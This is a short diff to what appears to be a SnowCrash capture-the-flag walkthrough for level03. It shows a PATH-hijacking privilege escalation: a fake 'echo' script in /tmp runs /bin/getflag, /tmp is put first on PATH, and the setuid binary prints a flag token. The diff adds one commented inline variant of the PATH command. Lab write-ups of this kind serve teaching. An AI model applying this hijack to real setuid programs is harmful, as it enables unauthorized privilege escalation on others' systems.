@@ -39,6 +39,7 @@ level03@SnowCrash:~$ vi /tmp/echo
 #!/bin/bash
 /bin/getflag
 level03@SnowCrash:~$ chmod +x /tmp/echo
+# level03@SnowCrash:~$ PATH="/tmp:$PATH" ./level03
 level03@SnowCrash:~$ export PATH="/tmp:$PATH"
 level03@SnowCrash:~$ ./level03
 Check flag.Here is your token : qi0maab88jeaj46qoumi7maus
